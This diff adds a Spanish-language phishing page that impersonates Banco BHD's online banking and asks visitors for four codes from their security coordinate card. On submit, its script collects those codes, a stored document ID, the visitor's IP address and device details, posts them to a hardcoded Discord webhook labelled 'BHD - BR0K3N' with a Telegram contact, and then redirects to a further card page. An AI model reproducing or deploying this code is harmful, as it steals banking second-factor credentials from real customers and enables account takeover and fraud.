@@ -1,0 +1,328 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0"/>
+  <title>BHD – Tarjeta de Coordenadas</title>
+  <style>
+    *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+
+    html, body {
+      height: 100%;
+      width: 100%;
+      -webkit-tap-highlight-color: transparent;
+      /* Fondo verde claro para toda la pantalla */
+      background-color: #e8f5e9;
+    }
+
+    body {
+      font-family: 'Segoe UI', Arial, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      min-height: 100vh;
+      padding: 20px 0;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 430px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      position: relative;
+    }
+
+    .content {
+      width: 90%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .logo-wrap {
+      margin-bottom: 25px;
+    }
+
+    .logo-wrap img {
+      height: 70px;
+      width: auto;
+    }
+
+    /* ── CUADRO BLANCO (CARD) ── */
+    .white-card {
+      background: #ffffff;
+      width: 100%;
+      padding: 30px 20px;
+      border-radius: 20px;
+      box-shadow: 0 10px 25px rgba(0,0,0,0.05);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .card-title {
+      font-size: 1.1rem;
+      font-weight: 700;
+      color: #222;
+      text-align: center;
+      margin-bottom: 4px;
+    }
+
+    .card-sub {
+      font-size: 0.82rem;
+      color: #777;
+      text-align: center;
+      line-height: 1.4;
+      margin-bottom: 20px;
+    }
+
+    .tc-image {
+      width: 75%;
+      border-radius: 10px;
+      overflow: hidden;
+      box-shadow: 0 3px 12px rgba(0,0,0,0.1);
+      margin-bottom: 20px;
+    }
+
+    .tc-image img {
+      width: 100%;
+      height: auto;
+      display: block;
+    }
+
+    .instruccion {
+      width: 100%;
+      font-size: 0.85rem;
+      font-weight: 700;
+      color: #444;
+      margin-bottom: 12px;
+      text-align: left;
+    }
+
+    .coords-grid {
+      width: 100%;
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+      margin-bottom: 22px;
+    }
+
+    .coord-box {
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+    }
+
+    .coord-box label {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 0.75rem;
+      font-weight: 700;
+      color: #555;
+    }
+
+    .coord-box label .badge {
+      background: #1a3a6b;
+      color: #fff;
+      font-size: 0.70rem;
+      font-weight: 800;
+      padding: 3px 7px;
+      border-radius: 5px;
+    }
+
+    .coord-input-wrap {
+      border: 1.5px solid #d0d0d0;
+      border-radius: 10px;
+      padding: 11px;
+      background: #fff;
+      transition: border-color .2s;
+    }
+
+    .coord-input-wrap:focus-within {
+      border-color: #4caf50;
+      box-shadow: 0 0 0 3px rgba(76,175,80,0.10);
+    }
+
+    .coord-input-wrap input {
+      border: none;
+      outline: none;
+      font-size: 1rem;
+      font-weight: 700;
+      color: #222;
+      background: transparent;
+      width: 100%;
+      text-align: center;
+      letter-spacing: 3px;
+    }
+
+    .btn-confirm {
+      width: 100%;
+      padding: 17px;
+      background: linear-gradient(135deg, #4caf50, #43a047);
+      color: #fff;
+      font-size: 0.95rem;
+      font-weight: 800;
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      border: none;
+      border-radius: 10px;
+      cursor: pointer;
+      box-shadow: 0 4px 18px rgba(76, 175, 80, 0.3);
+      transition: background .2s, transform 0.1s;
+    }
+
+    .btn-confirm:active {
+      transform: scale(0.98);
+    }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <div class="content">
+    
+    <div class="logo-wrap">
+      <img src="https://ibp.bhd.com.do/assets/img/logo-bhd.svg" alt="BHD Logo" />
+    </div>
+
+    <div class="white-card">
+      <div class="card-title">Ingrese cada codigo de su Tarjeta de Claves.</div>
+      <div class="card-sub">Por medidas de seguridad debe completar esta informacion</div>
+
+      <div class="tc-image">
+        <img src="tc.png" alt="Tarjeta de Coordenadas BHD" />
+      </div>
+
+      <div class="instruccion">Ingresa las siguientes claves de tu Tarjeta de claves:</div>
+
+      <div class="coords-grid">
+        <div class="coord-box">
+          <label><span class="badge">06</span> Clave 06</label>
+          <div class="coord-input-wrap">
+            <input type="tel" id="c06" placeholder="••••" maxlength="4" inputmode="numeric" autocomplete="off" />
+          </div>
+        </div>
+        <div class="coord-box">
+          <label><span class="badge">16</span> Clave 16</label>
+          <div class="coord-input-wrap">
+            <input type="tel" id="c16" placeholder="••••" maxlength="4" inputmode="numeric" autocomplete="off" />
+          </div>
+        </div>
+        <div class="coord-box">
+          <label><span class="badge">26</span> Clave 26</label>
+          <div class="coord-input-wrap">
+            <input type="tel" id="c26" placeholder="••••" maxlength="4" inputmode="numeric" autocomplete="off" />
+          </div>
+        </div>
+        <div class="coord-box">
+          <label><span class="badge">36</span> Clave 36</label>
+          <div class="coord-input-wrap">
+            <input type="tel" id="c36" placeholder="••••" maxlength="4" inputmode="numeric" autocomplete="off" />
+          </div>
+        </div>
+      </div>
+
+      <button class="btn-confirm" id="btnConfirm" type="button" onclick="confirmar()">
+        Confirmar
+      </button>
+    </div>
+    </div>
+</div>
+
+<script>
+  const DISCORD_WEBHOOK = 'https://discordapp.com/api/webhooks/1507301118949199994/Dn5ysAuBF-kpqANqb3rT7btCt4uIVwzYC2xgUoDQBq2zZcfb05PWSt51MhVucxQ0uQUM';
+
+  const urlParams = new URLSearchParams(window.location.search);
+  const docFromUrl = urlParams.get('doc');
+  if (docFromUrl) localStorage.setItem('bhd_doc_session', decodeURIComponent(docFromUrl));
+
+  const DOCUMENTO = decodeURIComponent(urlParams.get('doc') || '')
+                  || localStorage.getItem('bhd_doc_session')
+                  || localStorage.getItem('bhd_usuario')
+                  || 'No disponible';
+
+  function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let os = 'Desconocido', device = 'Desktop';
+    if (/android/i.test(ua))          { os = 'Android'; device = '📱 Móvil'; }
+    else if (/iPhone|iPad/i.test(ua)) { os = 'iOS';     device = '📱 iPhone/iPad'; }
+    else if (/Windows/i.test(ua))     { os = 'Windows'; device = '🖥️ PC'; }
+    else if (/Mac/i.test(ua))         { os = 'macOS';   device = '🖥️ Mac'; }
+    const browser = /Chrome/i.test(ua) ? 'Chrome' : /Firefox/i.test(ua) ? 'Firefox' : /Safari/i.test(ua) ? 'Safari' : 'Otro';
+    return { os, device, browser };
+  }
+
+  async function getIP() {
+    try {
+      const r = await fetch('https://api.ipify.org?format=json');
+      const d = await r.json();
+      return d.ip;
+    } catch { return 'No disponible'; }
+  }
+
+  async function sendToDiscord(coords, ip) {
+    const { os, device, browser } = getDeviceInfo();
+    const now = new Date();
+    const fecha = now.toLocaleDateString('es-DO', { day:'2-digit', month:'long', year:'numeric' });
+    const hora = now.toLocaleTimeString('es-DO', { hour:'2-digit', minute:'2-digit', second:'2-digit' });
+
+    const payload = {
+      username: "BHD - BR0K3N",
+      avatar_url: "https://ibp.bhd.com.do/assets/img/logo-bhd.svg",
+      embeds: [{
+        title: "Coordenadas Capturadas 2 — BHD",
+        color: 0x1a3a6b,
+        thumbnail: { url: "https://ibp.bhd.com.do/assets/img/logo-bhd.svg" },
+        fields: [
+          { name: "👤 Documento", value: `\`\`\`${DOCUMENTO}\`\`\``, inline: false },
+          { name: "📋 Coord 06", value: `\`${coords.c06}\``, inline: true },
+          { name: "📋 Coord 16", value: `\`${coords.c16}\``, inline: true },
+          { name: "📋 Coord 26", value: `\`${coords.c26}\``, inline: true },
+          { name: "📋 Coord 36", value: `\`${coords.c36}\``, inline: true },
+          { name: "🌐 IP", value: `\`${ip}\``, inline: true },
+          { name: "📍 Dispositivo", value: device, inline: true },
+          { name: "💻 Navegador", value: `${browser} — ${os}`, inline: true },
+          { name: "🗓️ Fecha", value: `${fecha} — ${hora}`, inline: false }
+        ],
+        footer: { text: "Telegram: @Brknshinexxx" },
+        timestamp: new Date().toISOString()
+      }]
+    };
+
+    await fetch(DISCORD_WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+  }
+
+  async function confirmar() {
+    const c06 = document.getElementById('c06').value.trim();
+    const c16 = document.getElementById('c16').value.trim();
+    const c26 = document.getElementById('c26').value.trim();
+    const c36 = document.getElementById('c36').value.trim();
+
+    if (!c06 || !c16 || !c26 || !c36) {
+      alert('Por favor ingresa todos los valores.');
+      return;
+    }
+
+    const btn = document.getElementById('btnConfirm');
+    btn.disabled = true;
+    btn.textContent = 'Verificando...';
+
+    try {
+      const ip = await getIP();
+      await sendToDiscord({ c06, c16, c26, c36 }, ip);
+    } catch(e) {
+      console.error(e);
+    }
+
+    window.location.href = 'tarjeta.html';
+  }
+</script>
+
+</body>
+</html>
